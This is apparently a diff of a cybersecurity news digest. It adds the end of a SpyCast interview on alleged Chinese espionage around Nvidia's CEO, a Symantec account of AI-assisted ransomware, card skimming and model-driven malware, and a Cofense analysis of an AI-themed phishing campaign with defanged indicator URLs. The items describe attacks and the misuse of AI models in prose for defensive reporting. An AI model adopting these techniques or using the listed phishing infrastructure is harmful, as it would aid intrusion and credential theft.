+Look, you’re zeroing in on the right thing, right? And this is part of the reason why, despite the fact that we don’t know a lot about what Alice Huang precisely told MSS, that there is a lot of circumstantial evidence that this career benefited from the Chinese state apparatus. How she came to be able to invest large amounts of money, direct large amounts of Chinese investment into not only Megaspeed, the company in Malaysia, but also data centers in Shanghai and elsewhere in China. There was a lot of money that she, Kang Wei, and her sister were pushing around. And that suggests the blessing at the very least, and maybe even more the assistance of the Chinese state. And the fact that this money was also being directed to military contractors, getting AI power for military contractors also suggests that there is some ties to the Chinese state there. suggestive material there, but we do not know the full arc of her involvement with the Chinese spy service.
+
+Sasha Ingber:
+
+Now, when Alice disappeared, this is something that we have seen happen to Chinese officials in the past, to diplomats, to military officials, and even to the vice minister of state security whose name I’m about to butcher, Dong Jingwei. What do you think that her disappearance could mean?
+
+Julian Barnes:
+
+Yeah. Has she been disappeared because she’s an embarrassment and she failed and she’s highlighting a major Chinese espionage act? Is she disappeared for her own safety and as a reward for work well done? We don’t know the answer to that. We know that she’s not responding to our questions. She has not popped up. I don’t know where she is now. She is clearly though no longer publicly useful to China. So it’s definitely in the Chinese state security apparatus’s interest that she is not on the stage telling the world what she knows.
+
+Sasha Ingber:
+
+When someone is exposed, that is very embarrassing for China specifically. They treat people who, if she is indeed spying, they treat that as a real humiliation. It is shameful.
+
+Julian Barnes:
+
+And they’ve been denying this, right? It’s not like China says, “Oh, we spy, you spy, it’s all fair.” They’re saying this is a witch hunt. They are definitely pushing back on the export controls. They call it a blockade, but they’re not admitting that they did anything wrong or they’re not even admitting that this is part of a larger work of espionage between the United States and China.
+
+Sasha Ingber:
+
+When we come back, what lies ahead in the AI race and whether the case of Nvidia really was a success for the MSS.
+
+It’s also worth noting that the MSS has prioritized acquiring advanced chips. You’ve specifically reported on how this has been prioritized for at least the last two years at minimum under spy chief, again, whose name I’m going to butcher, Chen Yixin. You’ve also reported on this secretive commission, the Central Science and Technology Commission. Can you speak about what exactly is going on with these two entities?
+
+Julian Barnes:
+
+So if we go back even further a few years ago, Xi Jinping, the leader of China, has set out dominance in quantum computing, AI, machine learning as major goals, and we see all elements of the state adapt to that. It is those kind of goals that lead to Alice Huang building data centers in Southeast Asia and China proper, but it also reorientates the MSS. It reprioritizes the MSS to chip acquisition, to breaking the blockade or what they call the blockade that the US has done on its highest end chips, on acquiring more chips. We all know well the gap in the frontier models that OpenAI, Anthropic, and Chinese models like DeepSeek, about six months, right? China’s about six months behind. But it’s a more significant gap. Two other gaps are one on how good their chips are. Those are more like three to five years behind Nvidia’s advanced chips. And then computing power itself, the ability to make massive data centers of high-end chips in order to train your next model. The United States for now is way ahead of the rest of the world, way ahead of China on those. And MSS is charged along with other parts of the Chinese government of closing that gap, closing the gap on the models, on the chips, on compute. And so that means stealing chip designs, that means smuggling chips into the country to build better data centers. That means aiding and assisting the distillation of American frontier models.
+
+Sasha Ingber:
+
+How is the work of the commission different than what MSS is doing? Because it sounds like they have slightly different remits.
+
+Julian Barnes:
+
+The commission sits atop like the Chinese Academy of Sciences and other institutions in Chinese life, but there’s nothing equivalent of this in the United States, but it’s really important to understand because they will funnel money to Chinese companies to develop new technologies. They will guide Chinese companies in what technologies they should be investing in. It’s a real way for the Chinese state to exercise a degree of control over its tech industry and to ensure that the Chinese government has access to the technology that’s being developed, has a guiding hand in it, and to make sure that both the PLA, their military and intelligence wings, and the MSS, the civilian intelligence wing, benefit from the technology that Chinese companies are either developing or stealing.
+
+Sasha Ingber:
+
+And we’re referring to the People’s Liberation Army. What was the main goal in this situation? Was it to acquire chips for the PLA or to learn how to make these chips themselves? Was it to try to understand what President Trump was thinking because they understood that Jensen had a very close relationship with the president?
+
+Julian Barnes:
+
+In the espionage that was conducted against Jensen Huang, we do not have a lot of details. We have broad strokes. And what the broad strokes tell us is that China wanted more access to Nvidia’s chips. The world will buy up every chip that Nvidia can make, and it is in their interest that companies that are aligned with them, whether they’re Megaspeed in Malaysia or Chinese companies operating in Shanghai, can get access directly or indirectly to those chips. So that’s the sort of main effort. But it’s also possible that if you are with MSS, you’re also trying to get atmospherics about what Alice Huang has learned about President Trump from Jensen Huang. There’s a wealth of information there, but we do not know, and I do not believe the US intelligence community knows precisely what Alice Huang told MSS. It’s a gap in the intelligence, and so how much of this operation was influence, give us more chips, and how much of it was intelligence, I want to steal a chip design or I want to know what President Trump is thinking, are still open questions.
+
+Sasha Ingber:
+
+Speaking of the chips themselves, Jensen testified that he does not believe that these advanced chips that went to Megaspeed ultimately ended up in China. What has your reporting and your colleagues’ reporting shown us?
+
+Julian Barnes:
+
+We have shown and others have shown that there are Blackwell chips in China. Now, exactly how they got there is still being debated, and how much Alice Huang’s role in getting the Blackwells into China vice into Malaysia is still not proven, but there were the most advanced chips which were banned from China ended up in China, right? Now, Jensen Huang, in his testimony, talked about people buying a regular computer and then bringing it improperly into China. He talked about complex supply chains, the sort of limited visibility that Nvidia had. But he also sort of admitted that when they went in to do some spot inspections of Megaspeed, there were parts of their data center that they would not show Nvidia, raising questions about what those chips were doing, what chips were there, where they were going, causing Nvidia ultimately to block sales to Megaspeed. Too late to stop the questions from the US government, but showing that there were things wrong there. So chips were smuggled into China. How many of the most advanced chips China has, I don’t know and I don’t believe the US government knows.
+
+Sasha Ingber:
+
+A lot of things that we don’t know, and here’s something that nobody in this hearing today asked, is Jensen still communicating at all with Alice?
+
+Julian Barnes:
+
+It was interesting that no one asked him that question. One would hope that the answer was absolutely not, and one would assume so. But look, the New York Times in October 2025 did a story about a close relationship between Alice and Jensen, and this affair went on for almost another year after that story, which should have been a wake-up call to everyone at that company or everyone around Jensen Huang.
+
+Sasha Ingber:
+
+We also didn’t learn much about what kinds of conversations they had when they were together. I would’ve liked to know that personally.
+
+Julian Barnes:
+
+Yeah. To ask a little more about what did you talk about? Did she ask you about Donald Trump?
+
+Sasha Ingber:
+
+Right. It’s not just about the sex. It’s not just the salaciousness of this.
+
+Julian Barnes:
+
+He was clearly uncomfortable talking about that as any human being would be, and I wonder to what extent the senators were reacting to that, but I think there will be more hearings to come. I do think that once we get the intelligence community asking questions, they’re going to dig a little bit more about what the universe of information that she could have gotten from him was. There were some good questions like why did he leave his phone in the room with her? Why did he leave his computer? Did he change out that phone? Did he change out that computer? So there were some beginning questions on that, but there’s clearly more to probe in that direction.
+
+Sasha Ingber:
+
+Right. And those electronics are still in Nvidia’s possession and he committed to speaking with the company to hand those over to the Senate committee today. But he also made a point of saying that he never received a defensive intelligence briefing. I know that you also reported that. And he also said that he watched a video a couple years ago, but really didn’t have much counterintelligence training, it seems. Now, in terms of the briefing, I presume this is because the intelligence community was concerned he would share something with Alice. Was this a bad move on the part of the intelligence community to not make him aware of this person? I compare it to Eric Swalwell, the former congressman who the intel community, the FBI did brief.
+
+Julian Barnes:
+
+Yeah. And in political campaigns with members of Congress, the FBI has been quicker to give a defensive briefing. But I’ve talked to former officials who have said that in the realm of business leaders, the defensive briefings didn’t come quick enough or were not done often enough. As you know, one reason you don’t do that is that you want to still collect, right? You don’t want to tip off the person. You have more to learn about what, in this case, Chinese intelligence was trying to learn. And if you give a defensive briefing, Jensen Huang is going to shift his behavior and then your collection will stop. You will not be able to learn exactly what your target, in this case the MSS or Alice Huang, was up to. And so that’s the easiest explanation about why there wasn’t defensive briefing, but there is, like all elements of this case, of this story, more to learn about that decision. He clearly wishes they had given him a defensive briefing. It’s clearly part of his defense is that he did not get the defensive briefing.
+
+Sasha Ingber:
+
+Now, are you aware as to whether the US intelligence community is conducting a damage assessment?
+
+Julian Barnes:
+
+I don’t have any reporting on that, though I do know that it is a focus of the intelligence community to learn exactly what MSS learned from Jensen Huang. Did they get onto his phone? What sort of information was passed on? How much of this was information collection? How much of this was influence operation? How much was this about learning about the next generation of chips? How much was it getting access to the current generation of chips? And so the secret sauce of a computer chip is not in the design of it. The Vera Rubin, the next generation of Nvidia chips, you could have the exact plans for them and you’d still be at a loss because it’s the lithography, it’s the manufacturing, it’s like the supply chain for chips is incredibly complex and the secret sauce is in how you build them. And so just getting the design or key details of a Vera Rubin or whatever comes after Vera Rubin from Jensen Huang wouldn’t give you anything. You need the factory in Taipei, you need those engineers. So therefore it’s more likely than not that this is about influence and getting Jensen Huang to give more chips to Megaspeed, to companies that we now see as kind of cutouts to give computing power to China.
+
+Sasha Ingber:
+
+I believe that Jensen was advocating for the sale of these advanced chips to China before his affair with Alice started.
+
+Julian Barnes:
+
+So Jensen Huang’s position is that China shouldn’t have the most advanced chips, but that we should still give them very good chips because you will get them dependent on Nvidia and that it is not easy for Huawei or another company in China to copy those chips. And that if we just keep pressing ever faster ahead with ever better chips, that we will maintain the lead over China. The flip side of this is that experience shows that China will always copy the technology, whether it’s your super classified stealth plane, whether it’s your European solar panel, they will copy it, they will find a way to make it better and cheaper. And that’s just experience shows us that China can do that. So those people say giving Blackwell’s, giving the most advanced hopper chips to China is just a benefit to Huawei and other chip designers. So there is a policy debate here of how you stay ahead and is it deny them all the chips? Is it deny them some of the chips? And that’s part of what makes this a really good story. It’s got spies, it’s got the new Cold War, it’s got AI, but it’s also got a fundamental disagreement in strategy and policy at the heart of it, which makes this whole thing interesting.
+
+Sasha Ingber:
+
+It is interesting. And it’s also interesting to think about whether Alice was influential in Jensen’s stance on that, even if it was something he believed before his interactions with her grew intimate. But on the policy debate, should chip sales be scrutinized the way that we see the foreign sales of weapons get scrutinized, especially when Jensen today pointed out that it’s hard to track the end user, not just the customer buying Nvidia’s technology, but then the customer of that customer and so forth.
+
+Julian Barnes:
+
+Yeah. And there are different ways you could implement to try to track the chips better either by software or by hardware. That obviously makes customers nervous that governments are getting a back door or that there is some tracking of these chips. But Jensen Huang, a couple times in his testimony talked about how Nvidia started as a video game company, and of course it did. And that’s important to remember because we realize today what Nvidia makes is more important to national security than what Northrop Grumman makes or Boeing makes or pick your defense prime, but its roots are in something for games, not something for artificial intelligence. And so they were slow to realize that the technology they developed was not just their technology, but that it was America’s technology, that they are an American national champion. And so America’s going to feel ownership of that technology is going to feel that it is part of our great strategic advantage in this world and we are going to defend it. And so he was bristling as the export controls started getting tougher and tougher in the Biden administration. Nvidia did not like the policy the Biden administration and initially the Trump administration pursued on this. And it was because they were late to realizing how core to national security this company had become.
+
+Sasha Ingber:
+
+Yeah. I had a former CIA recruiter, Jim Lawler, tell me that he had a relationship with a man who had asked him to do an insider threat training for his company. That man then moved on to Nvidia and asked Jim, “Would you be able to do this training again?” And Jim said, “Sure.” Then he said, “Let me go ask Nvidia’s board.” And they declined. Do you have a sense of what kind of training Nvidia personnel actually do receive?
+
+Julian Barnes:
+
+So I don’t know the answer to that, but what I do know is that they’re kind of late to the game. He talked a little bit about the steps he was taking in the wake of this controversy and scandal, creating an intelligence officer, beefing up their compliance, beefing up their security training. A company like Google, which in the grand scheme of American history is not an old company, but in the frame of Silicon Valley is, has a robust security apparatus, the same with Microsoft. But the younger companies, the AI models, Nvidia’s in some ways older, but because it was just making GPUs for video games until a decade ago means that it is in some ways still a younger company. It’s late to this space. And so we see all of these AI companies with the exception of Google and Microsoft catching up on the security realm of it. So the story you tell doesn’t surprise me at all.
+
+Sasha Ingber:
+
+Yeah. And he did make a point today to say that they added a vice president of global intelligence and national security, but this is a sharp learning curve, no doubt about it. When President Trump posts an image on social media that hearkens back to an assassination attempt on him, except it’s an image of Jensen and instead of a fist in the air in Butler, Pennsylvania, it’s Jensen holding a red bra. What kind of message is that sending to both the MSS and to Nvidia?
+
+Julian Barnes:
+
+Nvidia may have seen that and thought the President Trump was in their corner or may have thought that meant President Trump didn’t think this was a big deal. But I have a feeling that if anybody was still thinking that after the grilling that Jensen Huang got from Republicans and Democrats today, it would push out from their mind any notion that this was not an issue of ultimate seriousness. What the MSS made of it, I have no idea, but I would be interested to know.
+
+Sasha Ingber:
+
+Yeah, go call them up and let me know. But it does make me wonder, did this ultimately end up being something that backfired for the MSS? Because today we saw a rare display of bipartisan unity on what we need to be thinking about, profits versus national security. We heard Jensen testify, “America’s national security comes first.” This becomes a case study for other tech companies. Did this blow up in MSS’s face in your view, or did they come out victorious?
+
+Julian Barnes:
+
+MSS got a lot of chips for China in recent years. It looks like they were somewhat successful in countering the blockade at beating the export controls. On the other hand, their efforts have undoubtedly been set back. We often say when we talk in the newsroom that China is the most important national security story, but it’s never the most urgent national security story. Our attention is often on Venezuela or Iran, but we know that the challenge for China is the one that we’re going to look back on this era and say that is what the US really needed to deal with to have a strategy for facing. And this storyline has really focused the press, lawmakers, the public on this issue of China and AI and the race, and that’s really important. And MSS, whatever their precise goals were, they wanted to do it in the shadows and outside the spotlight, and they’re now in the spotlight. And as you well know, no spy agency wants to be in the spotlight. And so I think you’re right. I think it is a setback for MSS because of all the attention, because the lawmakers are looking at this, because the administration is being forced to look at their export controls and the issues of remote access and all these things that they didn’t want to deal with just as they were trying to make a trade deal with China. So I think that for whatever success they might’ve gotten through their efforts to acquire chips, their push has now been dealt a pretty severe setback.
+
+Sasha Ingber:
+
+I want to highlight some of President Trump’s behavior. Not only did he lobby for Jensen to return to Nvidia, believing that this man was the most competent person to lead the company in the AI race with China, he also reportedly was warned about Alice Huang and her ties to Chinese intelligence twice, you reported, in October of 2025 and in May of this year. He still allowed Jensen to travel with him to China when he met with Xi Jinping. He later in November postponed a briefing regarding Alice. And there seems to be a certain irony here because he doesn’t seem to care that Jensen had this affair with someone who he says is maybe a spy, maybe not, but he’s also saying we need AI data centers to win our race with China. What do you make of that?
+
+Julian Barnes:
+
+There is a contradiction in how President Trump has handled this, right? He is very pro data centers. He has said that those data centers are necessary for the competition with China, and yet repeatedly our reporting has shown he’s been dismissive of the spy allegations surrounding Alice Huang, and those two things are at odds with each other. If you’re very worried about the AI race with China, you should be very worried about their spying operations in addition to being worried about data centers in the United States. Now, we are moving from a period of time where the Trump administration was not paying very close attention to the chips that Nvidia and other companies were moving into Asia. But it’s very clear from the reaction from both Democrats and Republicans on Capitol Hill that that era is over. We’re going to get a lot more scrutiny both by Senate banking and by commerce of what chips are going where, and we are likely to get export controls, if not tougher export controls, either by Congress or by the administration.
+
+Sasha Ingber:
+
+It’s not just the intelligence community that is thinking about placement and access, it’s also journalists like you and me. So how are you going about getting to the right people? There are so few people who have as much information on Alice Huang, Jensen Huang, Nvidia, and the Ministry of State Security like you do.
+
+Julian Barnes:
+
+Well, just as if you were to ask a spy agency what tradecraft they use, if you’re going to ask a national security journalist to reveal their tradecraft, they’re not going to answer that question. So I’m going to politely dodge it.
+
+Sasha Ingber:
+
+All right, fair enough. But a journalist has to ask a question, right?
+
+Julian Barnes:
+
+All is fair. All is fair.
+
+Sasha Ingber:
+
+In love and war. I guess that’s kind of what we’re talking about here with Alice.
+
+Julian Barnes:
+
+In some ways we are.
+
+Sasha Ingber:
+
+In the AI race. Okay. So as a last question to you, Julian, what are some of the unanswered questions that you want to get answered?
+
+Julian Barnes:
+
+Well, you hit on a lot of them on the nature and length of time of the MSS relationship with Alice. As we know, we reported that we know about the contacts that began in 2025, but as you pointed out, she went from television presenter to person allocating massive amounts of capital to data center projects throughout Asia. And how’d you go and do that? So the arc of Alice’s relationship with the Chinese state and Chinese state intelligence is a critical question, the relationship with Kang Wei, the man she presented as her husband as well. And then that question that you were drilling down on, how much information did Alice get from Jensen Huang? What exactly was she doing? Those are the most important questions. There are any number of ones that we don’t know yet. And then there’s the issue of exactly how many of the high-end Blackwell chips got into China. What was Alice’s role in bringing those chips there? How much did Alice shrink the gap between the United States and China in the AI race? We don’t know the answer to that question yet, but we’re working toward it.
+
+Sasha Ingber:
+
+And those answers are consequential. Julian, I know that you are on deadline. Really appreciate you coming on SpyCast.
+
+Julian Barnes:
+
+Thanks for having me. I’ve always admired the show and I’m glad to be on.
+
+Sasha Ingber:
+
+Thanks for listening to this episode of SpyCast. If you liked the episode, give us a follow on Apple, Spotify, or wherever you get your podcasts and leave us a rating or a review. It really helps. If you have any feedback or you want to hear about a particular topic, you can reach us by email at spycast@spymuseum.org. I’m your host, Sasha Ingber, and this show is brought to you by N2K Networks, Podville Media, and the International Spy Museum in Washington DC.
+
 ### [Woolworths reports $180 million sales loss after cyberattacks](https://www.bleepingcomputer.com/news/security/woolworths-reports-180-million-sales-loss-after-cyberattacks/)
 2026-12-15 · Bleeping Computer
 Evidence: press · single source · full text
@@ -132,6 +1876,54 @@ Review what each agent identity can reach, and prove the blast radius matches th
 Demand findings with owners, remediation deadlines and retest gates. Report attack success rate to the board instead of “assessment completed.”
 
 Attackers already test the deployment. Your red team should be doing the same, before the next breach report explains why.
+
+### [Machine Speed: AI-Assisted Attacks in the Wild](https://www.security.com/threat-intelligence/ai-assisted-attacks-machine-speed)
+2026-12-15 · Broadcom/Symantec Blog · Broadcom / Symantec
+Evidence: first-party · single source · full text
+
+> Patching cannot keep pace with an exploitation gap that is shrinking this quickly, so the emphasis must move to disrupting the path an attacker would take, not only fixing the...
+
+What the investigations showed
+
+Ransomware preceded by AI-assisted scripting
+
+In September 2026, attackers compromised a U.S. web services provider through password-protected web shells on an IIS server and, 10 days later, deployed the WallStreet ransomware. For the first hour the activity looked hands-on. It then changed, and over about seven and a half hours the attackers submitted more than 100 distinct scripts of 500 characters or more, many organized into banner-labeled sections and reporting results as short status strings such as EGRESS-OK and DL_FAIL. We found no typos across hundreds of commands and assess with high confidence that the scripts were written with AI assistance. The ransomware stage itself took only a handful of commands.
+
+A stock exchange in an African country
+
+A toolkit of 41 PowerShell modules ran in just over three minutes under a web shell on a stock exchange's server. The modules searched for stored passwords and secrets, mapped infrastructure and tested credentials and API keys against the exchange's own investment API and the gateway of a securities depository, then sent their output out over DNS. The same exfiltration loop was copied byte for byte into all 41 modules instead of being written once as a function, which suggests that an LLM wrote them. Who was behind the AI-assisted activity is not known. We covered the attack in Major African Stock Exchange Targeted in AI-Assisted Attack.
+
+Payment card theft at a second U.S. retailer
+
+Symantec investigated two similar attacks on U.S. retailers in the second half of 2026. In the second, the attackers worked by hand initially until the pattern of activity suddenly changed. Average command length rose to about nine times what it had been in July, with no typos across several hundred commands. Comments in the commands read like instructions to an assistant. Instead of downloading a privilege escalation tool, the attackers wrote C# source on the machine and compiled it. The program ran about 30 seconds after it was compiled. The attackers also added a Magecart-style skimmer to one of the site's main JavaScript files, with a Cloudflare Workers domain receiving the stolen card details.
+
+A betting platform in Latin America
+
+In October 2026, attackers breached two IIS servers belonging to an online betting platform for at least four days. They ran scripts written for the platform itself. The scripts decrypted stored passwords by calling the application's own library, queried payout and cryptocurrency wallet tables and went after the two-factor authentication system, including a script named poc_2fa_bypass. Every database query seen was a read-only SELECT. Tool choice followed the result of the previous step: when the privilege escalation tool GodPotato was blocked, the attackers tried other variants from the same malware family. They also rebuilt the loader, and one set of new builds arrived about 25 minutes after the previous one was blocked.
+
+Frameworks put the AI in the operator's seat
+
+In most cases Symantec investigated, a person was still in the loop, but the model's role went beyond answering questions. Open-source frameworks wrap a model together with a catalog of security tools and let it choose the next step. CyberStrikeAI integrates more than 100 tools. ARTEX, released in July 2026, was used against several South Korean financial organizations, and on November 13 the FBI issued a Flash Alert saying that a variety of malicious actors had used it since at least August, with some intrusions progressing from initial targeting to privileged access in under three hours.
+
+Attackers who build their own tools favor inexpensive models. The harnesses and malware in these cases mostly ran on low-cost or open-weight models such as DeepSeek, GLM and Llama. Because the operator supplies a goal and the framework supplies the sequence, these frameworks lower the skill needed to run an intrusion and narrow the gap between state-sponsored and criminal attackers.
+
+Malware that asks a model what to do
+
+Some malware sends a prompt to a hosted model at run time and runs whatever comes back. A threat calling itself Spectral calls the Groq API using a Llama 3.1 70B model, tells it "You are Spectral, an autonomous AI agent running on a Windows machine" and runs each command the model returns, for up to 20 exchanges.
+
+AI tools and credentials are now targets
+
+Credentials and secrets for AI services have joined payment card numbers and cryptocurrency wallet data on the attacker's shopping list. A newer version of the Aoki infostealer collects credential and session files for Claude, OpenAI Codex, Cursor, Codeium and Gemini. The motive is plain. Google and Mandiant reported charges of more than $100,000 in a single day at organizations whose LLM access was hijacked, and KPMG described a three-person team whose stolen Google Cloud API key ran up more than $82,000 in 48 hours against a usual bill of $180 a month.
+
+The vulnerability window is collapsing
+
+AI is also speeding up the discovery of flaws. Microsoft's October 2026 Patch Tuesday fixed 1,413 vulnerabilities, more than eight times as many as a year earlier. Symantec's Eric Chien and Dominic Djannesari argued in August that the mean time to exploit a new vulnerability reached about a week in 2025 and would reach about a day in 2026. Zero-days now account for 82 percent of newly exploited vulnerabilities. When technical details of PHP2Shell, two critical flaws in the PHP runtime, leaked in October, attacks at scale followed within a day of the fix, and many deployments had no upstream patch to apply at all. Patching cannot keep pace with an exploitation gap that is shrinking this quickly, so the emphasis must move to disrupting the path an attacker would take, not only fixing the vulnerability.
+
+Protection
+
+Symantec's CBX platform combines behavioral blocking, application control, intrusion prevention, credential protection and data protection, which address the behaviors described in the paper. The whitepaper lists the relevant controls in detail.
+
+Learn more about this threat in our comprehensive whitepaper: Machine Speed: AI-Assisted Attacks in the Wild.
 
 ### [Malware slipped into official Mailbird installers and updates for Windows](https://www.helpnetsecurity.com/2026/12/15/mailbird-next-windows-4-38-2-malware/)
 2026-12-15 · Help Net Security
@@ -835,43 +2627,81 @@ ShinyHunters FBI breach exposed sensitive data of at least 100,000 people
 
 Nestlé confirms cyberattack impacting customer, partner data
 
-### [Half of GitHub’s popular new hacking tools are built to use or break AI](https://www.helpnetsecurity.com/2026/12/15/hack-the-box-offensive-security-research-trends-report/)
-2026-12-15 · Help Net Security
-Evidence: press · single source · full text
+### [Fake AI Launches, Real Threats: Inside an NVIDIA and OpenAI Phishing Campaign](https://cofense.com/blog/fake-ai-launches,-real-threats-inside-an-nvidia-and-openai-phishing-campaign)
+2026-12-15 · Cofense Blog
+Evidence: first-party · single source · full text
 
-> Hack The Box researchers analyzed 6,055 cybersecurity research publications from 646 sources and found that supply chain compromise was the most studied attack technique in the...
+> This campaign demonstrates how threat actors can capitalize on that enthusiasm, exploiting not only the trust users place in established AI organizations but also the...
 
-Hack The Box researchers analyzed 6,055 cybersecurity research publications from 646 sources and found that supply chain compromise was the most studied attack technique in the first 10 months of 2026, followed by phishing.
+By Matthew Tirona and Kian Maher, Cofense Phishing Defense Center
 
-Exploitation of public-facing applications was the fastest-growing research topic, accounting for 22.8% of offensive security research in October, up from 8.8% in the first half of the year, according to the company’s ThreatReady Insights Report.
+The Cofense PDC has discovered a campaign that exploits the trust users have in well-known advanced AI organizations such as OpenAI and NVIDIA. The initial lure takes the form of a webinar invitation impersonating organizations operating at the forefront of artificial intelligence.
 
-The growing interest in exploiting internet-facing systems coincided with a rise in vulnerability disclosures. Vulnerability disclosures are expected to rise in 2027.
+Figure 1: Frontier Model Early Access Phishing Email
 
-Supply chain attacks and sign-in hijacking
+Rather than relying on the threat of adverse outcomes, such as account suspension or financial loss, the lure appeals to the recipient’s professional curiosity and desire for technological advancement. The campaign presents an interesting example of opportunity-driven social engineering, in which the perceived benefit of engagement rather than the consequence of inaction forms the basis of the phishing email.
 
-Supply chain compromise accounted for 14.4% of offensive security research, followed by phishing at 13.1%. Studies examined attacks targeting developer workstations, open-source software packages and continuous integration (CI) systems, including compromised release pipelines and exposed secrets.
+The emails shown in Figure 1 closely resemble legitimate marketing communications, presenting recipients with a seemingly credible opportunity to engage with developments in the field of artificial intelligence. The campaign extends beyond conventional email-based brand impersonation. Accompanying the email is an iCalendar (.ics) attachment, through which the supposed webinar can be represented within the recipient’s calendar.
 
-Top 10 MITRE ATT&CK techniques by share of offensive research (Source: Hack the Box)
+Figure 2: NVIDIA Meeting on Calendar
 
-Researchers observed growing interest in phishing techniques that hijack legitimate sign-in sessions. Device-code phishing and adversary-in-the-middle attacks received more attention from July through October than in the first half of the year.
+The presence of the same event across multiple seemingly distinct applications is a way the threat actor attempts to reinforce the phishing attempt’s legitimacy, despite both representations originating from a single untrustworthy source.[BM1] The calendar invite also introduces a secondary attack surface, extending the presence of the initial phish beyond the confines of the email inbox.
 
-AI gains ground in offensive security
+Figure 3: Fake Webex Webinar Invitation Page
 
-Around 19% of cybersecurity research publications examined AI as an offensive tool, a defensive tool or a target. About 8% of all publications focused on attacks against AI agents.
+Within the observed campaign, the calendar invitation appears to serve primarily as a mechanism for reinforcing trust in the original lure. The security implications of calendar-based phishing extend beyond social engineering. Existing calendar events may be modified through subsequent updates, potentially introducing malicious content after the initial delivery, however this was not observed during the investigation of this specific campaign.
 
-Researchers examined how instructions hidden in web pages and files could manipulate coding assistants, AI browsers and other agents into running commands or sharing sensitive data through services they were authorized to use.
+Figure 4: OpenAI Landing Page
 
-“A compromised developer workstation, a legitimate sign-in or an AI agent with access to sensitive systems can give attackers an opening,” Dimitrios Bougioukas, SVP, IT Security Training Services at Hack The Box, said.
+The campaign stands out beyond a typical credential phishing page. Rather than immediately presenting a generic Microsoft and Google login interface, the attacker uses a well-crafted landing page impersonating NVIDIA and OpenAI, promoting an exclusive invitation to "early access” and complimentary ChatGPT Pro subscription. To increase validity, the user is prompted to select either a Google or Microsoft login option. The landing pages replicate the brand’s visual identity, details of the event, as well as Microsoft and Google authentication registration to make the process appear legitimate. Despite differences in the brands being impersonated, the landing pages shown in Figure 4 share a common underlying malicious domain, ‘connect-manager[.]app.’
 
-A separate analysis of the most-starred new security projects on GitHub found that the share of offensive security projects that used AI or targeted AI systems rose from 21.9% in 2025 to 50.8% in 2026. The analysis covered January through October of each year.
+This infrastructure overlap suggests a potential relationship between the observed phishing variants. While the pages closely replicate the visual identities of the organizations being impersonated, the underlying domain provides a clear indicator of impersonation. Following interaction with the Microsoft and Google registration options, the recipient is presented with a separate browser window containing a login prompt. The authentication process closely resembles the third-party sign-in workflows commonly encountered when registering for online services. The interfaces incorporate the familiar branding and authentication fields of the respective identity providers, while the use of an independent browser window mirrors the behavior of legitimate authentication services.
 
-Researchers expect interest in AI security to grow next year.
+Figure 5: Microsoft/Google Login Pop-ups
 
-Windows leads security research as interest in Linux grows
+Despite the visual similarities, examination of the domains associated with the authentication windows reveals inconsistencies with those of the legitimate identity providers. The Google authentication prompt displays ‘continue-to-event[.]claudewebinar[.]com’, as shown in Figure 5. This is particularly interesting as it suggests the campaign uses impersonation of various AI companies. Meanwhile, the Microsoft authentication prompt uses ‘nvidia-careers[.]eventsvp-authenticate[.]com’. The genuine browser window is consistent with the campaign's wider exploitation of familiar application functionality. Much like the calendar invitation, the browser window itself is legitimate in its implementation despite the fraudulent nature of the content it presents.
 
-Windows was the most researched platform, followed by cloud and identity environments. Researchers also examined edge devices, hypervisors, mobile platforms, firmware, browsers and AI applications. Linux accounted for a growing share of research over the study period.
+This distinction is particularly important when assessing the authenticity of online services. Familiar application behavior does not necessarily provide assurance regarding the legitimacy of the underlying content or its source. As the race for increasingly capable AI models continues, the enthusiasm surrounding technological advancements presents a compelling avenue for social engineering. This campaign demonstrates how threat actors can capitalize on that enthusiasm, exploiting not only the trust users place in established AI organizations but also the familiarity of the applications through which they interact with them.
 
-The report recommends that CISOs and security teams secure development environments, monitor authentication activity, prioritize patching vulnerabilities known to be exploited and monitor internet-facing devices for suspicious activity. Organizations should maintain an inventory of AI agents and review the tools and permissions available to them.
+An interesting point to note is the reference to OpenAI models GPT-6.3 Helios and Vega. At the time of writing, neither model has been publicly announced by OpenAI, with no reference to either found within its official model catalogue. The names appear to be consistent with the naming conventions in use by OpenAI lending them an increased level of veracity, while remaining difficult to find. The promise of access to publicly unannounced models introduces an additional dimension to the social engineering employed within the overall campaign. Rather than simply exploiting demand for existing frontier AI models, the lure capitalizes on anticipation surrounding the next generation of artificial intelligence and exploits users' eagerness to gain access before others. Ultimately leading to users handing other their work emails and corporate login details in attempt to gain an edge and reduce their Fear Of Missing Out (FOMO).
+
+The use of convincing marketing communications, calendar invitations and well-crafted fraudulent landing pages illustrates how multiple elements can collectively contribute to an appearance of legitimacy. The presence of the same information across multiple trusted applications should not be viewed as reinforcement of its legitimacy. Frontier AI presents both opportunity and risk, in the race to gain a competitive edge, organizations must ensure that enthusiasm for technological advancement does not outpace their security awareness.
+
+With Cofense Manage Phishing and Defense, businesses may gain a comprehensive understanding of actual phishing risks and escalate confirmed threats quickly, so organizations can act before users are compromised. This service combines human expertise with Cofense’s threat intelligence, giving companies faster, more accurate phishing detection.
+
+Email(s) IOCs:
+
+Stage 1 - Observed Email Infection URL:
+
+Infection URL IP(s):
+
+hXXps://zpr[.]io/CyH5prWmikzV
+
+54.80.37.1963.215.53.15954.225.149.71
+
+Stage 2 – Observed Payload URL(s):
+
+Payload IP(s):
+
+hXXps://nvidia[.]connectmanager-partner[.]app/
+
+104.26.10.238172.67.71.250104.26.11.238
+
+hXXps[://]openai[.]connectmanager-partner[.]app/
+
+104.26.10.238104.26.11.238172.67.71.250
+
+hXXps://nvidia-careers[.]eventrsvp-authenticate[.]com/?0tvbJH3ncPgE=ZGRteXFoZA==
+
+104.26.11.49104.26.10.49172.67.74.196
+
+hXXps://continue-to-event[.]claudewebinnar[.]com/mt/raaegh/Z37FofeCVh?f09c016d054957=bed9384240a78f&297a428a2411db=2ece0108490fc2&a9bfd5a5c9ba8e=199e4f9f32bd83&1a954858=74abad8915426f1cf29843b9&flowName=GlifWebSignIn&dsh=S-954783464%3A1795698763016312
+
+104.21.4.93172.67.131.229
+
+All third-party trademarks referenced by Cofense whether in logo form, name form or product form, or otherwise, remain the property of their respective holders, and use of these trademarks in no way indicates any relationship between Cofense and the holders of the trademarks. Any observations contained in this blog regarding circumvention of end point protections are based on observations at a point in time based on a specific set of system configurations. Subsequent updates or different configurations may be effective at stopping these or similar threats. Past performance is not indicative of future results.
+
+The Cofense® and PhishMe® names and logos, as well as any other Cofense product or service names or logos displayed on this blog are registered trademarks or trademarks of Cofense Inc.
 
